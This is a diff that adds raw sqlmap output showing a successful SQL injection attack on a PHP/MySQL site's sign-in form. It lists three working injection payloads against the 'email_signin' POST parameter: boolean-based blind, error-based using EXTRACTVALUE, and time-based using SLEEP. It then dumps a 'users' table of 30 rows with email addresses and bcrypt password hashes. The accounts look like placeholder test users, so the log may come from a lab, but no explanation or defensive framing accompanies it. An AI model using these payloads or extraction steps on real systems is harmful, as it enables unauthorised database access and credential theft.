@@ -1,0 +1,55 @@
+sqlmap identified the following injection point(s) with a total of 334 HTTP(s) requests:
+---
+Parameter: email_signin (POST)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: email_signin=user1@sgu.com' AND 6225=6225 AND 'gPkd'='gPkd&password_signin=123&login=Sign in
+
+    Type: error-based
+    Title: MySQL >= 5.1 AND error-based - WHERE, HAVING, ORDER BY or GROUP BY clause (EXTRACTVALUE)
+    Payload: email_signin=user1@sgu.com' AND EXTRACTVALUE(9531,CONCAT(0x5c,0x7176716b71,(SELECT (ELT(9531=9531,1))),0x7171787171)) AND 'Wcwj'='Wcwj&password_signin=123&login=Sign in
+
+    Type: time-based blind
+    Title: MySQL >= 5.0.12 AND time-based blind (query SLEEP)
+    Payload: email_signin=user1@sgu.com' AND (SELECT 3675 FROM (SELECT(SLEEP(5)))xBYw) AND 'oCdm'='oCdm&password_signin=123&login=Sign in
+---
+web application technology: PHP, Nginx
+back-end DBMS: MySQL >= 5.1 (MariaDB fork)
+Database: sql_45_32_120_75
+Table: users
+[30 entries]
++----+----------------+-------+----------+--------------------------------------------------------------+-----------+-----------+-----------+--------------+
+| id | email          | token | lastname | password                                                     | date_time | firstname | is_active | mobilenumber |
++----+----------------+-------+----------+--------------------------------------------------------------+-----------+-----------+-----------+--------------+
+| 51 | user51@sgu.com | NULL  | Luser 51 | $2a$10$j6ALvtPANKcnuJDE1eFVH.b973.2U9ehNrdqiz52vgwXDDCfO7rCa | NULL      | FUser 51  | 1         | NULL         |
+| 52 | user52@sgu.com | NULL  | Luser 52 | $2a$10$I6CJhudj513y1NvWUkMtPei5.bpnZIxwd.DGB6.o.y8FsCEAZ6yUW | NULL      | FUser 52  | 1         | NULL         |
+| 53 | user53@sgu.com | NULL  | Luser 53 | $2a$10$bb7CPsNeL1a1NyGFRqqwgOc6uDukfBsTRMsfWCM9BPIF7.FM8Vxo. | NULL      | FUser 53  | 1         | NULL         |
+| 54 | user54@sgu.com | NULL  | Luser 54 | $2a$10$4xoJNWdYXDmly4jUMtdg.uh1zckh5nbZboIGIh9LKWDcm0i4iIVGq | NULL      | FUser 54  | 1         | NULL         |
+| 55 | user55@sgu.com | NULL  | Luser 55 | $2a$10$w0foNhjnJosBpqQXAu2pkuYhAvU9G6F2a2hU.CQKggjwkqVmOuzcy | NULL      | FUser 55  | 1         | NULL         |
+| 56 | user56@sgu.com | NULL  | Luser 56 | $2a$10$JGnupsnGiFHveXuFcJFFMersno1EtJTL1tvPgZIIgd65HMoKiDm/6 | NULL      | FUser 56  | 1         | NULL         |
+| 57 | user57@sgu.com | NULL  | Luser 57 | $2a$10$nAZq7f7PAv8KyPyNP8iXPumcxGTjPClgQ9qRpC.RECmAkhyRHtHxC | NULL      | FUser 57  | 1         | NULL         |
+| 58 | user58@sgu.com | NULL  | Luser 58 | $2a$10$xdvRhmTUK3jde.Is053EFONy4X8QUpambZOHflq5JNbD5NdF5l6Hi | NULL      | FUser 58  | 1         | NULL         |
+| 59 | user59@sgu.com | NULL  | Luser 59 | $2a$10$QdElWuA/GY986J1pGJZuIuviFvwUjQ.AZmDvNbtFn3D.SFZM4B8qe | NULL      | FUser 59  | 1         | NULL         |
+| 60 | user60@sgu.com | NULL  | Luser 60 | $2a$10$TVMqLkkKyB2flGwMiuodKedXnXUguzBkmDUfLAnrS6NagWlGwBBWe | NULL      | FUser 60  | 1         | NULL         |
+| 61 | user61@sgu.com | NULL  | Luser 61 | $2a$10$TSHxBckqUZec.b4kjZ8SE.hEMR/zj3Pj8FvQ92.VBpfPfKfN6QDWW | NULL      | FUser 61  | 1         | NULL         |
+| 62 | user62@sgu.com | NULL  | Luser 62 | $2a$10$qHGIxav9B4d5EFQcgbm.AeR9Z2B710ezMW6tkyW.tTC.xzAHrM/Yy | NULL      | FUser 62  | 1         | NULL         |
+| 63 | user63@sgu.com | NULL  | Luser 63 | $2a$10$dPPyuHAp8WxwDcNl9IYxR.PIV7RgvkvP6pMfGbmCQSgV9/IczeW4q | NULL      | FUser 63  | 1         | NULL         |
+| 64 | user64@sgu.com | NULL  | Luser 64 | $2a$10$PY0S7lXtepcTbTD6YjVLF.j4ZWim6l0WzWJsinfx5SkcSGP.dasJG | NULL      | FUser 64  | 1         | NULL         |
+| 65 | user65@sgu.com | NULL  | Luser 65 | $2a$10$z3sjZ66HDT.4TGGGfXlFJu86gaHvOybcBW5y0Wm9.Z.yiYt45PN5. | NULL      | FUser 65  | 1         | NULL         |
+| 66 | user66@sgu.com | NULL  | Luser 66 | $2a$10$2K6/8fIqmlpZ0paInaIMeeD7EvQuErWBr8P/XbmwzS7sJ6nPezwUm | NULL      | FUser 66  | 1         | NULL         |
+| 67 | user67@sgu.com | NULL  | Luser 67 | $2a$10$Y.27XhOeEDuoDRwz.w0cz.sB1B2xCNRz.2ezMKrf1Dmh8kzgvQkWm | NULL      | FUser 67  | 1         | NULL         |
+| 68 | user68@sgu.com | NULL  | Luser 68 | $2a$10$WrcjhhRhCQIt7K5vzVjSi.fRzXYTZsIOCBSjVLlK06FrK5jIi9tcq | NULL      | FUser 68  | 1         | NULL         |
+| 69 | user69@sgu.com | NULL  | Luser 69 | $2a$10$AmrxNdEzzcCZ6n1kOLAWDe.aHpXtUCSfkkt8VhQBuNCxhjVZd5bmy | NULL      | FUser 69  | 1         | NULL         |
+| 70 | user70@sgu.com | NULL  | Luser 70 | $2a$10$1yTjtjef6j9Z3T.xXKXnr.PuR7XSCNNOrxcMuAH7KLuNocKuZKKEa | NULL      | FUser 70  | 1         | NULL         |
+| 71 | user71@sgu.com | NULL  | Luser 71 | $2a$10$DkSulhhAhqe9361UfI/ifexfR5dop9ph3KnjSBnUzPZXkOJtQdzFO | NULL      | FUser 71  | 1         | NULL         |
+| 72 | user72@sgu.com | NULL  | Luser 72 | $2a$10$ofBDWd7ozUfMy2KguSpM7.Qog3zBgygOfqEOCg80X6AiZ/ZM/X4Si | NULL      | FUser 72  | 1         | NULL         |
+| 73 | user73@sgu.com | NULL  | Luser 73 | $2a$10$2mHvpXbA4BrhLGGZOWTiue6ScmyRnEELa5ONMyrgR3j4zsIL9yHdK | NULL      | FUser 73  | 1         | NULL         |
+| 74 | user74@sgu.com | NULL  | Luser 74 | $2a$10$UQMlz3vbjtJKTyjOQwkrjum6gUEKeNc34PMm8BxeBpekQ1.bvTQ7O | NULL      | FUser 74  | 1         | NULL         |
+| 75 | user75@sgu.com | NULL  | Luser 75 | $2a$10$HnWkVbeUgbH/GzSw2PKs/uI9s9CEMOn2qgP7ga5gvmxoLyHBAppym | NULL      | FUser 75  | 1         | NULL         |
+| 76 | user76@sgu.com | NULL  | Luser 76 | $2a$10$cOVWrcAPDi3MYQjwP5UYb.AAq6QPt8P2hx4TrpBQB0CU8RYkQakJO | NULL      | FUser 76  | 1         | NULL         |
+| 77 | user77@sgu.com | NULL  | Luser 77 | $2a$10$FDBzbb7Mz1U2CStKvcy3Mu4hGwmehkCWO3PQc0UTEYpR1D1.Ta5ki | NULL      | FUser 77  | 1         | NULL         |
+| 78 | user78@sgu.com | NULL  | Luser 78 | $2a$10$HbdCWWp5pwv5UX2/BG4aIOWpmPKqCxnRoZ6L4nTGA6YWa5wzwpuWq | NULL      | FUser 78  | 1         | NULL         |
+| 79 | user79@sgu.com | NULL  | Luser 79 | $2a$10$Ac8GpBglahFfJ2GrQlMKt.eb1Npx60ZbUwA9C7ce28HIJEq6vGRFi | NULL      | FUser 79  | 1         | NULL         |
+| 80 | user80@sgu.com | NULL  | Luser 80 | $2a$10$Am4xJRhmI2kRqXM0QP/81O6rit.SaiaT2r8mcsY8EK.i1QmITG0Sa | NULL      | FUser 80  | 1         | NULL         |
++----+----------------+-------+----------+--------------------------------------------------------------+-----------+-----------+-----------+--------------+
+
